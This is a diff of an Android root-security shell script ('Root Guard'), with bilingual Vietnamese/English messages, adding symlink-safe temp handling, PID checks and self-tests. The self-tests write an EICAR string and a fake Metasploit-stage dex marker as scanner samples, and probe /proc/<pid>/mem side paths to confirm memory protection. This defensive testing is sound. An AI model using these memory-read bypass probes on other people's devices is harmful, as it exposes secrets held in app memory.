         && say "Đã trả lại logo gốc và tắt tự cập nhật (bật lại: rguard splash on)." "Restored the original logo and turned off auto-update (turn on again: rguard splash on).";;
     *) splash_update;;
@@ -1246,8 +1302,9 @@ upd_apk() { # $1 tệp apk đã kiểm, $2 phiên bản, $3 = 1: khởi động 
   sz_=$(wc -c < "$1" | tr -d ' ')
   o_=$(pm install -r -S "$sz_" < "$1" 2>&1)
   case "$o_" in *Success*) ;; *)
-    cp "$1" /data/local/tmp/.rg_app.apk 2>/dev/null && chmod 644 /data/local/tmp/.rg_app.apk && o_=$(pm install -r /data/local/tmp/.rg_app.apk 2>&1)
-    rm -f /data/local/tmp/.rg_app.apk;; esac
+    # thư mục mới, tên ngẫu nhiên, chủ root: uid 2000 không giăng symlink hay tráo tệp được
+    td_=$(mktemp -d /data/local/tmp/rgXXXXXX 2>/dev/null) && chmod 755 "$td_" && cp "$1" "$td_/app.apk" && chmod 644 "$td_/app.apk" && o_=$(pm install -r "$td_/app.apk" 2>&1)
+    [ -n "$td_" ] && rm -rf "$td_";; esac
   case "$o_" in
     *Success*) log "cập nhật: app Root Guard -> $2"; [ $ru_ = 1 ] && monkey -p "$APP_PKG" -c android.intent.category.LAUNCHER 1 >/dev/null 2>&1
       post_note "Root Guard" "$(M "Đã cập nhật app Root Guard lên $2." "Root Guard app updated to $2.")";;
@@ -1266,13 +1323,9 @@ post_note() { # $1 tiêu đề, $2 nội dung
   if [ -d "/data/user/0/$APP_PKG" ] && am broadcast -a "$APP_PKG.NOTE" -n "$APP_PKG/.NoteReceiver" -f 0x10000020 \
        --es t "$1" --es m "$2" >/dev/null 2>&1; then return 0; fi
   # Gửi bằng uid của Shell (2000): một số ROM (vd Nubia) lặng lẽ bỏ thông báo "cmd notification" gửi bằng root.
-  # Nội dung đi qua tệp tạm để không vướng dấu nháy.
-  d_=/data/local/tmp/.rg_note; mkdir -p "$d_" && chmod 755 "$d_"
-  printf '%s' "$1" > "$d_/t"; printf '%s' "$2" > "$d_/m"; chmod 644 "$d_/t" "$d_/m"
-  if ! su 2000 -c 'cmd notification post -S bigtext -t "$(cat /data/local/tmp/.rg_note/t)" rg_alert "$(cat /data/local/tmp/.rg_note/m)"' >/dev/null 2>&1; then
-    cmd notification post -S bigtext -t "$1" rg_alert "$2" >/dev/null 2>&1
-  fi
-  rm -rf "$d_"
+  # Không qua tệp tạm: /data/local/tmp thuộc uid 2000, giăng được symlink để root ghi nhầm chỗ.
+  su 2000 -c "cmd notification post -S bigtext -t $(shq "$1") rg_alert $(shq "$2")" >/dev/null 2>&1 \
+    || cmd notification post -S bigtext -t "$1" rg_alert "$2" >/dev/null 2>&1
 }
 notify_new() {
   f="$RG_DATA/last_check.txt"; [ -f "$f" ] || return 0
@@ -1321,7 +1374,7 @@ cmd_watch() {
         pid_is "$(cat "$RG_DATA/watch.pid" 2>/dev/null)" "watch run" \
           || nohup sh "$RG_MOD/bin/rg" watch run >/dev/null 2>&1 &
         say "Đã bật: kiểm tra khi bạn mở màn hình, tối đa mỗi $(cat "$RG_DATA/watch_hours" 2>/dev/null || echo 3) giờ một lần. Tắt: rguard watch off" "Enabled: check when you turn on the screen, at most once every $(cat "$RG_DATA/watch_hours" 2>/dev/null || echo 3) hours. Turn off: rguard watch off";;
-    off) rm -f "$RG_DATA/watch_on"; [ -f "$RG_DATA/watch.pid" ] && kill "$(cat "$RG_DATA/watch.pid")" 2>/dev/null
+    off) rm -f "$RG_DATA/watch_on"; p_=$(cat "$RG_DATA/watch.pid" 2>/dev/null); pid_is "$p_" "watch run" && kill "$p_" 2>/dev/null
          pkill -f "logcat -b events -s screen_toggled" 2>/dev/null; rm -f "$RG_DATA/watch.pid"; say "Đã tắt kiểm tra khi mở màn hình." "Screen-on check turned off.";;
     every) case "$2" in ''|*[!0-9]*|0) say "Dùng: rguard watch every <số giờ, 1-24>" "Usage: rguard watch every <hours, 1-24>"; return 1;; esac
            echo "$2" > "$RG_DATA/watch_hours"; say "Tối đa mỗi $2 giờ một lần." "At most once every $2 hours.";;
@@ -1384,6 +1437,7 @@ su_watch() {
 su_watch_stop() {
   # giết vòng chờ, cả tiến trình con của nó (inotifyd, dmesg -w) - không giết dmesg -w của người khác
   for p_ in $(cat "$SU_ST/pids" 2>/dev/null) $(cat "$SU_ST/pid" 2>/dev/null); do
+    pid_is "$p_" suwatch || continue
     for c_ in $(ps -o pid= --ppid "$p_" 2>/dev/null) $(ps -A -o pid,ppid 2>/dev/null | awk -v p="$p_" '$2==p{print $1}'); do kill "$c_" 2>/dev/null; done
     kill "$p_" 2>/dev/null
   done
@@ -1432,7 +1486,7 @@ cm_event() { # $1 gói $2 cam|mic
   echo "$now_" > "$k_"
   w_=$( [ "$2" = cam ] && M "CAMERA" "CAMERA" || M "MICRO" "MICROPHONE")
   log "camera/mic: $1 dùng $2"
-  post_note "$(M "$w_ đang được dùng" "$w_ in use")" "$(M "$1 vừa bật $w_. Không phải bạn? Thu hồi: app Root Guard > Quét > Camera & micro. Không muốn báo app này: rguard privacy allow $1" "$1 just turned on the $w_. Not you? Revoke: Root Guard app > Scan > Camera & mic. Stop alerts for this app: rguard privacy allow $1")"
+  post_note "$(M "$w_ đang được dùng" "$w_ in use")" "$(M "$1 vừa bật $w_. Không phải bạn? Thu hồi: app Root Guard > Cài đặt > Công cụ > Camera & mic. Không muốn báo app này: rguard privacy allow $1" "$1 just turned on the $w_. Not you? Revoke: Root Guard app > Settings > Tools > Camera & mic. Stop alerts for this app: rguard privacy allow $1")"
 }
 cm_mic_now() { # app đang thu âm (dumpsys audio) -> cm_event
   dumpsys audio 2>/dev/null | sed -n '/RecordActivityMonitor/,/^$/p' | grep -oE '(uid|u/pid):?[ ]*[0-9]{4,6}' | grep -oE '[0-9]{4,6}' | sort -u |
@@ -1454,7 +1508,7 @@ cm_watch() {
   done
   rm -f "$CM_D/pid"
 }
-cm_stop() { p_=$(cat "$CM_D/pid" 2>/dev/null); [ -n "$p_" ] && { pkill -P "$p_" 2>/dev/null; kill "$p_" 2>/dev/null; }; pkill -f 'rg privacy run' 2>/dev/null; rm -f "$CM_D/pid"; }
+cm_stop() { p_=$(cat "$CM_D/pid" 2>/dev/null); pid_is "$p_" "privacy run" && { pkill -P "$p_" 2>/dev/null; kill "$p_" 2>/dev/null; }; pkill -f 'rg privacy run' 2>/dev/null; rm -f "$CM_D/pid"; }
 cmd_privacy() {
   a_=$1; [ $# -gt 0 ] && shift
   case "$a_" in
@@ -1525,8 +1579,11 @@ cmd_gatewatch() {
   echo $$ > "$GW_D/lock/pid"; : > "$GW_D/seen"
   t0_=$(date +%s)
   while :; do
-    l_=$(gw_left); [ "${l_:-0}" -gt 0 ] 2>/dev/null || break
-    [ $(( $(date +%s) - t0_ )) -lt 1800 ] || break
+    now_=$(date +%s); [ $(( now_ - t0_ )) -lt 1800 ] || break
+    # hỏi RootGuardK mỗi 20 giây thôi: mỗi lần hỏi in cả chục dòng vào dmesg, hỏi dày làm trôi nhật ký nhân
+    if [ "$now_" -ge "${nx_:-0}" ]; then
+      l_=$(gw_left); [ "${l_:-0}" -gt 0 ] 2>/dev/null || break
+      [ "$l_" -lt 20 ] && nx_=$((now_ + l_)) || nx_=$((now_ + 20)); fi
     ps -A -o PID,PPID,UID 2>/dev/null | awk 'NR>1 {u[$1]=$3; pp[$1]=$2} END {for (p in u) if (u[p]==0 && (pp[p] in u) && u[pp[p]]>=10000) print u[pp[p]]}' | sort -u |
       while read -r au_; do
         grep -qx "$au_" "$GW_D/seen" && continue; echo "$au_" >> "$GW_D/seen"
@@ -1616,7 +1673,6 @@ av_one() { # $1 đường dẫn TUYỆT ĐỐI -> các dòng "D lý do" (nguy hi
   rm -rf "${AV_D:?}/.t.$$"; rm -f "$AV_D/.tl.$$"
 }
 # ---- Đích quét: mỗi dòng "tên<TAB>đường dẫn thật". TAB (không dùng "|": mksh coi | trong ${x#*|} là toán tử) ----
-TB=$(printf '\t')
 av_pm_list() { # $@ cờ của pm (-3 = app người dùng cài) -> "gói<TAB>base.apk"
   pm list packages -f "$@" 2>/dev/null </dev/null | sed -n "s/^package:\(.*\.apk\)=\([A-Za-z0-9._]*\)\$/\2$TB\1/p"
 }
@@ -1691,7 +1747,7 @@ av_scan_run() {
   say "== Đã quét $na_ tệp: $nd_ nguy hiểm, $nw_ nghi vấn ==" "== Scanned $na_ files: $nd_ dangerous, $nw_ suspicious =="
   [ $nd_ -gt 0 ] && say "Gỡ app nguy hiểm: app > Cài đặt > Công cụ > Quản lý app (hoặc rguard app uninstall <gói>); tệp thì xoá trong tab Tệp." "Remove dangerous apps: app > Settings > Tools > Apps (or rguard app uninstall <pkg>); delete files in the Files tab."
   [ $nw_ -gt 0 ] && say "Nghi vấn = có hành vi giống mã độc nhưng app thật cũng có thể làm vậy - xem lại nguồn cài app đó." "Suspicious = behaves like malware but legitimate apps may do this too - check where you got that app."
-  log "quét virus: $na_ tệp, $nd_ nguy hiểm, $nw_ nghi vấn"; n_=$na_
+  [ -n "$AV_TEST" ] || log "quét virus: $na_ tệp, $nd_ nguy hiểm, $nw_ nghi vấn"; n_=$na_
   echo "AV_SCAN $na_ $nd_ $nw_"
 }
 av_follow() { # theo dõi lượt quét nền; Ctrl+C chỉ thôi xem, không dừng quét
@@ -1736,7 +1792,7 @@ av_test() { # thử thật cả hai bộ quét bằng mẫu vô hại, đi đún
   # chuỗi thử chuẩn EICAR (vô hại) và dex giả; tách khúc để chính tệp này không bị báo nhầm
   printf '%s%s%s' 'X5O!P%@AP[4\PZX54(P^)7CC)7}$' 'EICAR-STANDARD-ANTIVIRUS' '-TEST-FILE!$H+H*' > "$f1_"
   printf 'dex\n035\000 com/%s/stage ' metasploit > "$f2_"
-  o_=$(av_scan_run "$f1_" "$f2_"); rm -f "$f1_" "$f2_"
+  o_=$(AV_TEST=1; av_scan_run "$f1_" "$f2_"); rm -f "$f1_" "$f2_"
   if printf '%s\n' "$o_" | grep -q 'rg_test_yara.dex: .*RG_MAL_'; then say "[ĐẠT] Bộ quét luật (YARA) bắt được mẫu thử" "[PASS] The rule scanner (YARA) caught the test sample"
   else bad_=1; say "[TRƯỢT] Bộ quét luật (YARA) KHÔNG bắt được mẫu thử" "[FAIL] The rule scanner (YARA) MISSED the test sample"; fi
   if ! cv_ready; then say "[BỎ QUA] ClamAV chưa cài (tuỳ chọn)" "[SKIP] ClamAV is not installed (optional)"
@@ -1852,7 +1908,8 @@ cmd_av() {
     stop|dung) av_stop;;
     test|thu) av_test; return;;
     targets) av_targets "$@";;   # xem trước danh sách tệp sẽ quét (dùng cho bài thử)
-    last) if [ -s "$AV_D/scan.log" ]; then cat "$AV_D/scan.log"; else say "Chưa có lần quét nào chạy nền." "No background scan yet."; fi;;
+    last) if [ -s "$AV_D/scan.log" ]; then grep -v '^AV_' "$AV_D/scan.log"; av_scanning && say "(đang quét: $(cat "$AV_D/prog" 2>/dev/null))" "(still scanning: $(cat "$AV_D/prog" 2>/dev/null))"
+      else say "Chưa có lần quét nào." "No scan yet."; fi; return 0;;
     clamav) case "$1" in
         install|cai) cv_install;;
         update|capnhat) cv_db;;
@@ -1863,7 +1920,7 @@ cmd_av() {
       esac;;
     watch) case "$1" in
         on) rm -f "$AV_D/watch_off"; av_watch_start; say "Đã bật: tự quét app mới cài." "On: newly installed apps are scanned automatically.";;
-        off) mkdir -p "$AV_D"; : > "$AV_D/watch_off"; p_=$(cat "$AV_D/watch.pid" 2>/dev/null); [ -n "$p_" ] && { pkill -P "$p_" 2>/dev/null; kill "$p_" 2>/dev/null; }; rm -f "$AV_D/watch.pid"; rmdir "$AV_D/watch.lock" 2>/dev/null; say "Đã tắt tự quét app mới cài." "Automatic scan of new apps is off.";;
+        off) mkdir -p "$AV_D"; : > "$AV_D/watch_off"; p_=$(cat "$AV_D/watch.pid" 2>/dev/null); pid_is "$p_" "av watch" && { pkill -P "$p_" 2>/dev/null; kill "$p_" 2>/dev/null; }; rm -f "$AV_D/watch.pid"; rmdir "$AV_D/watch.lock" 2>/dev/null; say "Đã tắt tự quét app mới cài." "Automatic scan of new apps is off.";;
         run) av_watch;;
         *) [ -f "$AV_D/watch_off" ] && say "Tự quét app mới cài: TẮT" "Auto-scan new apps: OFF" || say "Tự quét app mới cài: BẬT" "Auto-scan new apps: ON";;
       esac;;
@@ -1888,7 +1945,11 @@ cmd_alerts() {
       say "Đổi: rguard alerts level relaxed|balanced|strict · không báo app dùng root: rguard alerts root allow <gói>" "Change: rguard alerts level relaxed|balanced|strict · stop root-use alerts for an app: rguard alerts root allow <pkg>";;
     level)
       case "$1" in relaxed|balanced|strict) ;; *) say "Dùng: rguard alerts level relaxed|balanced|strict" "Usage: rguard alerts level relaxed|balanced|strict"; return 1;; esac
-      echo "$1" > "$RG_DATA/alert_level"
+      ol_=$(al_level); echo "$1" > "$RG_DATA/alert_level"
+      if [ "$ol_" = strict ] && [ "$1" != strict ]; then
+        cmd_watch off >/dev/null 2>&1
+        [ ! -f "$RG_DATA/strict" ] || { need_maint >/dev/null 2>&1 && rm -f "$RG_DATA/strict"; } || say "  (Việc giữ lại bản cập nhật module vẫn bật; tắt: mở bảo trì rồi rguard strict off)" "  (Holding module updates is still on; turn it off: open maintenance, then rguard strict off)"
+      fi
       case "$1" in
         relaxed) echo change > "$RG_DATA/cammic_mode"; : > "$RG_DATA/gw_off"; echo danger > "$RG_DATA/notify_level";;
         balanced) echo now > "$RG_DATA/cammic_mode"; rm -f "$RG_DATA/gw_off"; echo all > "$RG_DATA/notify_level";;
@@ -2036,7 +2097,8 @@ cmd_appmgr() {
   case "$a_" in stop|disable|enable|uninstall|uninstall-user|restore|clear|quarantine|unquarantine|grant|revoke|appop)
     [ "$p_" = "$APP_PKG" ] && { say "Không thao tác trên chính Root Guard." "Not touching Root Guard itself."; echo CAM; return 1; }
     case "$a_" in disable|uninstall|uninstall-user|clear|quarantine)
-      [ "$p_" = me.bmax.apatch ] && { say "Không gỡ/tắt/xoá/cách ly APatch (mất root và cổng)." "APatch cannot be removed/disabled/cleared/quarantined (you would lose root and the gate)."; echo CAM; return 1; }
+      for m_ in me.bmax.apatch $(gw_mgr_pkgs); do
+        [ "$p_" = "$m_" ] && { say "Không gỡ/tắt/xoá/cách ly trình quản lý root $p_ (mất root và cổng)." "The root manager $p_ cannot be removed/disabled/cleared/quarantined (you would lose root and the gate)."; echo CAM; return 1; }; done
       if [ $f_ = 0 ] && am_core "$p_"; then say "$p_ là gói lõi của Android: thao tác này có thể làm máy lỗi. Chắc chắn thì thêm -f." "$p_ is a core Android package: this can break the phone. If you are sure, add -f."; echo CAM; return 1; fi;;
     esac;; esac
   case "$a_" in
@@ -2059,9 +2121,11 @@ cmd_appmgr() {
       am force-stop "$p_" >/dev/null 2>&1
       am_res pm suspend --user 0 "$p_" || { am_fail; return 1; }
       # bản ghi để bỏ cách ly trả lại đúng như cũ: quyền đã thu hồi, uid bị chặn mạng (nếu có tường lửa rguard fw)
-      { am_rt_perms "$p_" | while read -r n_ g_; do [ "$g_" = true ] && pm revoke "$p_" "$n_" >/dev/null 2>&1 && echo "perm $n_"; done
-        u_=$(am_uid "$p_"); if [ -n "$u_" ] && type cmd_fw >/dev/null 2>&1 && cmd_fw block "$u_" >/dev/null 2>&1; then echo "fw $u_"; fi
-      } > "$q_.new"; mv "$q_.new" "$q_"
+      # đã cách ly từ trước: giữ bản ghi cũ (quyền thu hồi lần trước vẫn phải trả lại được); app bạn tự chặn mạng từ trước thì không ghi
+      { cat "$q_" 2>/dev/null
+        am_rt_perms "$p_" | while read -r n_ g_; do [ "$g_" = true ] && pm revoke "$p_" "$n_" >/dev/null 2>&1 && echo "perm $n_"; done
+        u_=$(am_uid "$p_"); if [ -n "$u_" ] && ! fw_rows | grep -q "^$u_ " && type cmd_fw >/dev/null 2>&1 && cmd_fw block "$u_" >/dev/null 2>&1; then echo "fw $u_"; fi
+      } | sort -u > "$q_.new"; mv "$q_.new" "$q_"
       qn_=$(grep -c '^perm ' "$q_"); qf_=""; grep -q '^fw ' "$q_" && qf_=1
       log "app: cách ly $p_ (treo, thu hồi $qn_ quyền${qf_:+, chặn mạng})"
       am_ok "Đã cách ly $p_: tạm treo, thu hồi $qn_ quyền${qf_:+, chặn mạng}. Bỏ: rguard app unquarantine $p_" \
@@ -2138,7 +2202,7 @@ cmd_app() {
     sync) app_sync; say "Đã gửi trạng thái cho app." "Sent status to the app.";;
     stop|disable|enable|uninstall|uninstall-user|restore|clear|quarantine|unquarantine|perms|grant|revoke|appop|list|watch) cmd_appmgr "$@";;
     unlink)
-      [ -f "$SGF" ] || { say "Chưa bật cổng root." "Root gate is not enabled."; return 0; }
+      sg_set || { say "Chưa bật cổng root." "Root gate is not enabled."; return 0; }
       ou_=$(sed -n 's/^app=//p' "$SGF"); [ -n "$ou_" ] || { say "App chưa được link." "The app is not linked."; return 0; }
       nu_=$(sed -n 's/^uids=//p' "$SGF" | tr ',' '\n' | grep -vx "$ou_" | tr '\n' ',' | sed 's/,$//')
       nf_=$(grep -vE '^(uids|app)=' "$SGF"; echo "uids=$nu_")
@@ -2147,17 +2211,17 @@ cmd_app() {
     link)
       [ -d "$d_" ] || { say "Chưa cài app Root Guard ($APP_PKG)." "The Root Guard app is not installed ($APP_PKG)."; return 1; }
       u_=$(stat -c %u "$d_")
-      if [ -f "$SGF" ] && { ! sg_has_uid "$u_" || ! grep -qx "app=$u_" "$SGF" || ! pr_ids | grep -qx "$u_"; }; then
+      if sg_set && { ! sg_has_uid "$u_" || ! grep -qx "app=$u_" "$SGF" || ! pr_ids | grep -qx "$u_"; }; then
         nu_=$(sed -n 's/^uids=//p' "$SGF"); sg_has_uid "$u_" || nu_="${nu_:+$nu_,}$u_"
         # bảo vệ luôn bộ nhớ của chính app (PIN được gõ trong app) - cùng một lần ghi, cùng cửa sổ bảo trì
-        np_=$( { pr_ids; echo "$u_"; } | grep . | sort -un | head -n 16 | tr '\n' ',' | sed 's/,$//')
+        np_=$( { echo "$u_"; pr_ids; } | grep . | awk '!s[$0]++' | head -n 16 | tr '\n' ',' | sed 's/,$//')
         nf_=$(grep -vE '^(uids|app|protect)=' "$SGF"; echo "uids=$nu_"; echo "app=$u_"; echo "protect=$np_")
         if ! ( printf '%s\n' "$nf_" > "$SGF" ) 2>/dev/null; then
           say "Bị khoá. Mở bảo trì trước (APatch > KPModule > RootGuardK > Control: maint), rồi chạy lại." "Locked. Open maintenance first (APatch > KPModule > RootGuardK > Control: maint), then run again."; return 1; fi
         cat /dev/.rgk_sgreload >/dev/null 2>&1
         say "Đã thêm app Root Guard (uid $u_) vào cổng root: app chỉ có root khi bạn mở cổng, và mở cổng được bằng PIN ngay trong app (RootGuardK 0.15+)." "Added the Root Guard app (uid $u_) to the root gate: the app has root only while you open the gate, and you can open it with your PIN right in the app (RootGuardK 0.15+)."
         say "Đã bật bảo vệ bộ nhớ cho app Root Guard: không tiến trình nào khác đọc được PIN bạn gõ trong app (kiểm: rguard test protect)." "Turned on memory protection for the Root Guard app: no other process can read the PIN you type in it (check: rguard test protect)."
-      elif [ -f "$SGF" ]; then say "App Root Guard (uid $u_) đã nằm trong cổng root." "The Root Guard app (uid $u_) is already in the root gate."
+      elif sg_set; then say "App Root Guard (uid $u_) đã nằm trong cổng root." "The Root Guard app (uid $u_) is already in the root gate."
       else say "CHÚ Ý: chưa bật cổng root - app sẽ có root mọi lúc nếu bạn cấp. Nên bật: rguard sugate setup" "WARNING: the root gate is not enabled - the app will have root at all times if you grant it. Recommended: rguard sugate setup"; fi
       su_allowed | grep -qx "$APP_PKG" || say "Cấp root cho app: APatch > Siêu người dùng > bật Root Guard." "Grant root to the app: APatch > Superuser > enable Root Guard."
       app_sync; say "Đã gửi trạng thái cho app." "Sent status to the app.";;
@@ -2446,11 +2510,11 @@ st_parts_() {
     au_=$(stat -c %u "/data/user/0/$APP_PKG" 2>/dev/null)
     say "[ĐẠT] App Root Guard đã cài (uid $au_)" "[PASS] Root Guard app installed (uid $au_)"
     su_allowed | grep -qx "$APP_PKG" || say "[BỎ QUA] App chưa được cấp root trong APatch - TẮT trong app: mở cổng bằng PIN, terminal root, tab Tệp chế độ root" "[SKIP] The app has no root grant in APatch - OFF in the app: PIN gate, root terminal, Files root mode"
-  else say "[BỎ QUA] App Root Guard chưa cài - TẮT: thông báo qua app, giao diện nút bấm, terminal, mở cổng bằng PIN/vân tay (dùng WebUI hoặc lệnh rguard)" "[SKIP] Root Guard app not installed - OFF: notifications via app, button UI, terminal, PIN/fingerprint gate (use the WebUI or rguard commands)"; fi
+  else say "[BỎ QUA] App Root Guard chưa cài - TẮT: thông báo qua app, giao diện nút bấm, terminal, mở cổng bằng PIN/vân tay (dùng KPM › Điều khiển hoặc lệnh rguard)" "[SKIP] Root Guard app not installed - OFF: notifications via app, button UI, terminal, PIN/fingerprint gate (use KPM › Control or rguard commands)"; fi
   if [ -x /data/adb/apd ] || [ -x /data/adb/ap/bin/apd ]; then say "[ĐẠT] apd (APatch) có mặt" "[PASS] apd (APatch) present"
   elif [ -d /data/adb/ksu ] || [ -d /data/adb/magisk ]; then say "[BỎ QUA] Không phải APatch (KernelSU/Magisk) - TẮT: KPM, cổng root, khoá bảo trì; quét module và check vẫn chạy" "[SKIP] Not APatch (KernelSU/Magisk) - OFF: KPM, root gate, maintenance lock; module scan and check still run"
   else say "[BỎ QUA] Không thấy apd - danh sách app có root và cổng root có thể không đọc được" "[SKIP] apd not found - the root app list and root gate may be unreadable"; fi
-  if [ -f "$SGF" ]; then say "[ĐẠT] Cổng root đã bật" "[PASS] Root gate enabled"
+  if sg_set; then say "[ĐẠT] Cổng root đã bật" "[PASS] Root gate enabled"
   else say "[BỎ QUA] Cổng root chưa bật (rguard sugate setup) - app có root mọi lúc nếu được cấp" "[SKIP] Root gate not enabled (rguard sugate setup) - the app has root at all times if granted"; fi
   [ -n "$BB" ] || say "[BỎ QUA] Không có busybox của APatch - TẮT: báo ngay app mới có root (inotifyd)" "[SKIP] No APatch busybox - OFF: instant new-root-app alerts (inotifyd)"
   for i_ in boot notify suwatch net; do pv_on "$i_" || say "[BỎ QUA] Rà quét thụ động đang tắt: $(pv_name "$i_") (bật: rguard passive on $i_)" "[SKIP] Passive scan turned off: $(pv_name "$i_") (enable: rguard passive on $i_)"; done
@@ -2707,7 +2771,7 @@ test_sugate() {
     else say "[!!] 0. Không mở được app xác thực (chưa cài?) - cài một app xác thực rồi chạy lại. Dừng bài thử." "[!!] 0. Could not open an authenticator app (none installed?) - install one and run again. Stopping the test."; return 1; fi
   fi
   AC=
-  say "Lưu ý: nếu Termux có thể đã bị sửa (.bashrc, sudo), PIN gõ ở đây có thể bị ghi lại. Bình thường hãy mở cổng bằng WebUI." "Note: if Termux may have been tampered with (.bashrc, sudo), a PIN typed here could be recorded. Normally open the gate with the WebUI."
+  say "Lưu ý: nếu Termux có thể đã bị sửa (.bashrc, sudo), PIN gõ ở đây có thể bị ghi lại. Bình thường hãy mở cổng trong app Root Guard." "Note: if Termux may have been tampered with (.bashrc, sudo), a PIN typed here could be recorded. Normally open the gate in the Root Guard app."
   printf '%s' "$(M 'Nhập PIN của bạn (không hiện ra): ' 'Enter your PIN (hidden): ')"; rd; PIN=$REPLY
   [ -n "$PIN" ] || { say "Chưa nhập PIN." "No PIN entered."; return 1; }
   ok=0; bad=0
@@ -2742,8 +2806,8 @@ test_sugate() {
   # Dọn: mở lại cổng bằng mã của chu kỳ mới để đưa bộ đếm sai về 0
   if [ "$PINOK" = 1 ]; then
     say "(đưa bộ đếm sai về 0: chờ mã mới...)" "(resetting the wrong-try counter to 0: waiting for a new code...)"; wait_step; try "$PIN $(code) 15"
-    [ "$(f open_left)" -gt 0 ] 2>/dev/null && say "Cổng đã mở lại 15 phút, bộ đếm sai: $(f sai)/10" "Gate reopened for 15 minutes, wrong tries: $(f sai)/10" || say "Chưa mở lại được - mở bằng WebUI" "Could not reopen - open it with the WebUI"
-  else say "Cổng đang đóng - mở lại bằng WebUI khi đã chắc PIN" "Gate is closed - reopen it with the WebUI once you are sure of the PIN"; fi
+    [ "$(f open_left)" -gt 0 ] 2>/dev/null && say "Cổng đã mở lại 15 phút, bộ đếm sai: $(f sai)/10" "Gate reopened for 15 minutes, wrong tries: $(f sai)/10" || say "Chưa mở lại được - mở bằng app" "Could not reopen - open it in the app"
+  else say "Cổng đang đóng - mở lại trong app khi đã chắc PIN" "Gate is closed - reopen it in the app once you are sure of the PIN"; fi
   PIN=
   say "== $ok đòn bị chặn, $bad đòn lọt ==" "== $ok attacks blocked, $bad got through =="
 }
@@ -2781,7 +2845,7 @@ cmd_protect() {
       body=$(grep -v '^protect=' "$SGF" 2>/dev/null)
       # lưu ý: nhóm lệnh phải kết thúc bằng mã 0 (xoá app cuối cùng thì list rỗng -> "[ -n ] && echo" trả 1, báo KHOA nhầm)
       if ( { if [ -n "$body" ]; then echo "$body"; fi; if [ -n "$list" ]; then echo "protect=$list"; fi; } > "$SGF" ) 2>/dev/null; then
-        chmod 600 "$SGF"; ( : < /dev/.rgk_sgreload ) 2>/dev/null; echo OK
+        chmod 600 "$SGF"; ( : < /dev/.rgk_sgreload ) 2>/dev/null; sig_refresh "$1" "$(pr_pkg "$uid")"; echo OK
       else echo KHOA; return 1; fi;;
     ids) sed -n 's/^protect=//p' "$SGF" 2>/dev/null;;
     *)
@@ -2789,7 +2853,7 @@ cmd_protect() {
       for u in $(pr_ids); do
         n_=$(pr_pkg "$u"); if [ -n "$n_" ]; then echo "  - $n_ ($u)"; else say "  - (đã gỡ) uid $u" "  - (uninstalled) uid $u"; fi
       done
-      say "Thêm/bớt (cần maint): rguard protect add|del <tên gói>  - hoặc WebUI > Cài đặt > Bảo vệ bộ nhớ app" "Add/remove (needs maint): rguard protect add|del <package>  - or WebUI > Settings > App memory protection"
+      say "Thêm/bớt (cần maint): rguard protect add|del <tên gói>  - hoặc app > Cài đặt > Công cụ > Quản lý app" "Add/remove (needs maint): rguard protect add|del <package>  - or app > Settings > Tools > Apps"
       [ -n "$(pr_orphans)" ] && say "App đã gỡ: rguard protect del <uid>" "Uninstalled apps: rguard protect del <uid>"; return 0;;
   esac
 }
@@ -2801,7 +2865,7 @@ test_protect() {
   if [ -z "$ids" ]; then
     say "[BỎ QUA] Chưa bảo vệ app nào - không có gì để thử." "[SKIP] No protected apps yet - nothing to test."
     say "  Nên bảo vệ ít nhất chính app Root Guard (bạn nhập PIN trong đó): mở bảo trì rồi rguard protect add $APP_PKG" "  Protect at least the Root Guard app itself (you type your PIN in it): open maintenance, then rguard protect add $APP_PKG"
-    say "  (hoặc app > Cài đặt > Bảo vệ bộ nhớ app; rguard app link cũng tự thêm)" "  (or app > Settings > App memory protection; rguard app link also adds it)"
+    say "  (hoặc app > Cài đặt > Công cụ > Quản lý app; rguard app link cũng tự thêm)" "  (or app > Settings > Tools > Apps; rguard app link also adds it)"
     return 0; fi
   tu=$(grep -m1 '^com.termux ' /data/system/packages.list | cut -d' ' -f2); tu=${tu:-2000}
   ok=0; bad=0; n=0
@@ -2812,6 +2876,10 @@ test_protect() {
     n=$((n+1))
     o=$("$H" 0 open "/proc/$pid/mem" 2>&1)
     case "$o" in OK) bad=$((bad+1)); say "[LỌT] root đọc được bộ nhớ $pk" "[LEAK] root can read the memory of $pk";; *) ok=$((ok+1)); say "[CHẶN] root mở /proc/$pid/mem của $pk ($o)" "[BLOCKED] root opening /proc/$pid/mem of $pk ($o)";; esac
+    # đường vòng (vá ở RootGuardK 0.18): qua task/<tid>, và mở "mem" bằng đường tương đối
+    o1_=$("$H" 0 open "/proc/$pid/task/$pid/mem" 2>&1); Hr_=$(readlink -f "$H"); o2_=$(cd "/proc/$pid" 2>/dev/null && "$Hr_" 0 open mem 2>&1)
+    case "$o1_|$o2_" in *OK*) bad=$((bad+1)); say "[LỌT] root đọc được bộ nhớ $pk bằng đường vòng (task: $o1_, tương đối: $o2_) - cập nhật RootGuardK 0.18+" "[LEAK] root can read the memory of $pk through a side path (task: $o1_, relative: $o2_) - update to RootGuardK 0.18+";;
+      *) ok=$((ok+1)); say "[CHẶN] root đọc bộ nhớ $pk bằng đường vòng (task: $o1_, tương đối: $o2_)" "[BLOCKED] root reading the memory of $pk through side paths (task: $o1_, relative: $o2_)";; esac
     # app dùng chung uid với Termux (sharedUserId, vd com.termux.api): cùng uid thì nhân luôn cho đọc - không phải lỗ hổng
     if [ "$u" = "$tu" ]; then
       say "[BỎ QUA] Termux đọc bộ nhớ $pk: $pk dùng CHUNG uid $u với Termux (sharedUserId) nên với hệ thống chúng là một app - không thử được, không phải lọt" "[SKIP] Termux reading the memory of $pk: $pk SHARES uid $u with Termux (sharedUserId), so to the system they are one app - cannot be tested, not a leak"
@@ -2969,7 +3037,7 @@ fw_check_net() {
     broken) WARN=$((WARN+1)); add "[CHÚ Ý] Tường lửa theo app: có $wfn_ app trong danh sách chặn nhưng luật không chạy (hệ thống mạng vừa khởi động lại?) - nạp lại: rguard fw on" "[WARN] Per-app firewall: $wfn_ apps are on the block list but the rules are not active (network stack restarted?) - reload: rguard fw on";;
     off) [ "$wfn_" -gt 0 ] && { WARN=$((WARN+1)); add "[CHÚ Ý] Tường lửa theo app đang TẮT ($wfn_ app trong danh sách không bị chặn) - bật: rguard fw on" "[WARN] Per-app firewall is OFF ($wfn_ listed apps are not blocked) - turn on: rguard fw on"; };;
     na) [ "$wfn_" -gt 0 ] && { WARN=$((WARN+1)); add "[CHÚ Ý] Tường lửa theo app: máy không có iptables dùng được, $wfn_ app trong danh sách KHÔNG bị chặn" "[WARN] Per-app firewall: no usable iptables, $wfn_ listed apps are NOT blocked"; };;
